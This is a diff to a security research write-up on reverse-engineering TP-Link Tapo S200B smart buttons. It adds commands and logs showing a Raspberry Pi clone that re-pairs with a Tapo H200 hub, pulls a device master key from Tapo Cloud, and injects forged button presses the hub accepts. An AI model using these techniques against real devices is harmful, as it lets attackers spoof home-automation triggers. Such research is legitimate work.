@@ -358,9 +358,7 @@ These FCC test reports serve as good starting points for the reversing work.
 
 By opening up the `Tapo S200B Smart Button` we found out that it uses the `BAT32G133GC24SS` MCU chip. We were subsequently able to dump (and even debug!) the firmware from S200B using a J-Link debug probe.
 
-## Stay Tuned Folks!
-
-Note: Stay tuned; more updates are on the way for this page.
+## Updates
 
 ![Tapocalypse Sneak Peek 1](/images/Tapocalypse-1.png)
 ![Tapocalypse Sneak Peek 2](/images/Tapocalypse-3.jpg)
@@ -368,7 +366,119 @@ Note: Stay tuned; more updates are on the way for this page.
 
 We can now generate valid key-press events from our custom hardware platform.
 
-References:
+Update (21-December-2027): We have developed a fully interoperable hardware which is capable of mimicking a genuine `Tapo S200 Smart Button`!
+
+```bash
+$ sudo ./clone_rpi.py --pair --press 15 --sweep --r-hi 0x0020
+=== S200B RPi clone ===
+source     : data_flash.bin
+device_id  : 802ED8FB68790369DEB43CD78E71C80C244917CF
+key        : f23bc3b143a89b0fbbcdc311873669bd
+enc_key    : 98efcd58a64c422acXXXXXXXXXXXXXXX
+my_mac     : 0c:ef:15:39:02:27
+hub_mac    : e0:d3:62:2a:00:6c
+channel    : 0x19
+bind_count : 9
+
+== re-pair round 1/3 ==
+  TX cmd=0x07 seq=0 payload=8080 (21B)
+  TX cmd=0x07 seq=1 payload=808f (21B)
+  TX cmd=0x07 seq=2 payload=808b (21B)
+  TX cmd=0x08 seq=3 payload=01 (20B)
+  RX seq= 0 e0:d3:62:2a:00:6c -> 0c:ef:15:39:02:27 (HUB) cmd=0x09 payload=01 crc16=OK
+  TX cmd=0x0A seq=4 payload=0020fe4e8a (24B)
+  → sent 0x0A Rpair=0x0020FE4E byte=0x8a
+  RX seq= 0 e0:d3:62:2a:00:6c -> 0c:ef:15:39:02:27 (HUB) cmd=0x20 payload=14 76 4c f5 0f 51 3d 45 00 00 00 00 crc16=OK  [SEED/REKEY] seed=0x14764CF5 auth=0f513d45
+
+  ★ SEED from cmd 0x20: 0x14764CF5 (hub proof 0f513d45 matches pair_R)
+
+  TX cmd=0x21 seq=5 payload=79be127300000000000600 (30B)
+  → sent 0x21 proof=79be1273 tail=00000000000600
+  RX seq= 0 e0:d3:62:2a:00:6c -> 0c:ef:15:39:02:27 (HUB) cmd=0x22 payload=14 76 4c f5 0f 51 3d 45 crc16=OK  [SEED/REKEY] seed=0x14764CF5 auth=0f513d45
+
+  ★ SEED from cmd 0x22: 0x14764CF5 (hub proof 0f513d45 matches pair_R)
+
+
+== press 1/15 ==
+  TX press counter=2 R=0x00202846 seq=6 auth=4=b0a4ddac suffix=0006008c
+  RX seq= 0 e0:d3:62:2a:00:6c -> 0c:ef:15:39:02:27 (HUB) cmd=0x47 payload=00 00 00 01 9e a6 62 71 00 00 00 00 crc16=OK  [hub proof] counter=1 proof=9ea66271
+  0x47 proof=9ea66271 expected=9ea66271 ✓ ACCEPTED
+  press counter=2: ✓ ACCEPTED
+
+== press 2/15 ==
+  TX press counter=3 R=0x0020CD16 seq=7 auth=4=4b9d66ce suffix=0006008c
+  RX seq= 0 e0:d3:62:2a:00:6c -> 0c:ef:15:39:02:27 (HUB) cmd=0x47 payload=00 00 00 01 69 c1 a1 c6 00 00 00 00 crc16=OK  [hub proof] counter=1 proof=69c1a1c6
+  0x47 proof=69c1a1c6 expected=69c1a1c6 ✓ ACCEPTED
+  press counter=3: ✓ ACCEPTED
+
+== press 3/15 ==
+  TX press counter=4 R=0x0020713A seq=8 auth=4=0e6821c3 suffix=0006008c
+  RX seq= 0 e0:d3:62:2a:00:6c -> 0c:ef:15:39:02:27 (HUB) cmd=0x47 payload=00 00 00 01 1e 09 f1 fd 00 00 00 00 crc16=OK  [hub proof] counter=1 proof=1e09f1fd
+  0x47 proof=1e09f1fd expected=1e09f1fd ✓ ACCEPTED
+  press counter=4: ✓ ACCEPTED
+
+== press 4/15 ==
+  TX press counter=5 R=0x00200DB0 seq=9 auth=4=2667a74a suffix=0006008c
+  RX seq= 0 e0:d3:62:2a:00:6c -> 0c:ef:15:39:02:27 (HUB) cmd=0x47 payload=00 00 00 01 f5 ee d5 6d 00 00 00 00 crc16=OK  [hub proof] counter=1 proof=f5eed56d
+  0x47 proof=f5eed56d expected=f5eed56d ✓ ACCEPTED
+  press counter=5: ✓ ACCEPTED
+
+== press 5/15 ==
+  TX press counter=6 R=0x0020B151 seq=10 auth=4=109ac788 suffix=0006008c
+  RX seq= 0 e0:d3:62:2a:00:6c -> 0c:ef:15:39:02:27 (HUB) cmd=0x47 payload=00 00 00 01 f9 ef dc 01 00 00 00 00 crc16=OK  [hub proof] counter=1 proof=f9efdc01
+  0x47 proof=f9efdc01 expected=f9efdc01 ✓ ACCEPTED
+  press counter=6: ✓ ACCEPTED
+...
+```
+
+Clone a device using Tapo Cloud itself:
+
+```
+$ TAPO_EMAIL=username@gmail.com ./probe-tapo-key.sh --mac a8:42:a1:db:4f:25
+TP-Link password:
+A verification code was sent to the account email.
+Verification code: 123456
+thingName=802EE4652C1FE4CF9526D96479F6AAE2220FC5C4 mac=A842A1DB4F25 model=S200B type=SMART.TAPOSENSOR subThing=true nickname=Tapo S200B
+thingName: 802EE4652C1FE4CF9526D96479F6AAE2220FC5C4
+masterKey: ECXXXXXXXXXXXXXXXXXXXXXXXXXXXXXX
+CRC32(key, 4) = 25604c06  MATCH
+CRC32(key, 3) = d899b473  MATCH
+This masterKey matches the a8:42:a1:db:4f:25 hub proofs.
+
+./clone_rpi.py --print-identity   # optional check
+
+./clone_rpi.py --pair --press 1
+```
+
+Clone all devices and press one:
+
+```
+pi@rf:~ $ ./press_switch.py --select 9 --pair --press 1
+Selected switch: HackMe  0C:EF:15:39:02:27
+=== S200B RPi clone ===
+source     : built-in a8:42:a1:db:4f:25 profile (Tapo cloud masterKey verified)
+...
+
+== re-pair round 1/3 ==
+  TX cmd=0x07 seq=0 payload=8080 (21B)
+  TX cmd=0x07 seq=1 payload=808f (21B)
+  TX cmd=0x07 seq=2 payload=808b (21B)
+  TX cmd=0x08 seq=3 payload=01 (20B)
+...
+  0x47 proof=ae9a7c67 expected=ae9a7c67 ✓ ACCEPTED
+  press counter=2: ✓ ACCEPTED
+```
+
+BOOM! ;)
+
+![Tapocalypse Finale](/images/Tapocalypse-Finale.jpg)
+
+Note: While we were able to brute-force the `unknown bytes` previously and
+trigger a button press (eventually), our "core human insight" of abusing the
+re-pairing-at-reboot mechanism cracked the underlying `Tapo H200 Smart Hub`
+protections wide open!
+
+## References
 
 - [tp-link-decrypt](https://github.com/robbins/tp-link-decrypt)
 
@@ -377,3 +487,5 @@ References:
 - [Linux Kernel Documentation](https://www.raspberrypi.com/documentation/computers/linux_kernel.html)
 
 - [rfm300-rp2040](https://github.com/kholia/rfm300-rp2040/)
+
+- https://github.com/kholia/linux/tree/Sub-1G-CMOSTEK-v7 - Latest CMT2300A driver as of January-2027.
